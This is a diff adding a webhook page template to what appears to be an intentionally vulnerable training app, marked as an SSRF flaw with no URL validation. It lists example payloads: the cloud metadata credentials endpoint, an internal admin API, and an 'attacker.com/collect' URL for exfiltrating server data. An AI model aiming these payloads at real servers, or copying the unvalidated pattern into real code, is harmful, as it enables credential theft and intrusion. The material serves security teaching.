@@ -1,0 +1,46 @@
+{% extends "base.html" %}
+{% block title %}Webhook{% endblock %}
+{% block content %}
+<div class="card">
+  <h2>Webhook Notifications <span class="vuln-badge">VULN-5: SSRF</span></h2>
+  <p style="font-size:.85rem; color:#888; margin-bottom:1rem">
+    "Send real-time events to your endpoint." — No URL validation or allowlist.
+  </p>
+
+  {% if error %}
+  <div class="alert alert-error">{{ error }}</div>
+  {% endif %}
+
+  {% if success %}
+  <div class="alert alert-success">
+    Webhook delivered! Response code: <strong>{{ response_code }}</strong>
+    {% if response_body %}
+    <pre style="margin-top:.5rem; font-size:.8rem; background:#f0f8ff; padding:.5rem; border-radius:4px">{{ response_body }}</pre>
+    {% endif %}
+  </div>
+  {% endif %}
+
+  <!-- [VULN-5] webhook_url is passed directly to requests.post() -->
+  <form method="POST" action="/webhook">
+    <label>Webhook URL</label>
+    <input type="url" name="webhook_url" value="{{ request.form.get('webhook_url','') }}"
+           placeholder="https://your-server.com/hook">
+
+    <label>Event Type</label>
+    <select name="event_type">
+      <option value="test">test</option>
+      <option value="order_created">order_created</option>
+      <option value="payment_received">payment_received</option>
+    </select>
+
+    <button type="submit" class="btn btn-primary">Send Webhook</button>
+  </form>
+
+  <div style="margin-top:1rem; font-size:.85rem; color:#666">
+    <strong>Example payloads:</strong><br>
+    <code>http://169.254.169.254/latest/meta-data/iam/security-credentials/</code><br>
+    <code>http://internal-api.company.local/v1/admin/users</code><br>
+    <code>http://attacker.com/collect</code> — Exfiltrate server IP &amp; env
+  </div>
+</div>
+{% endblock %}
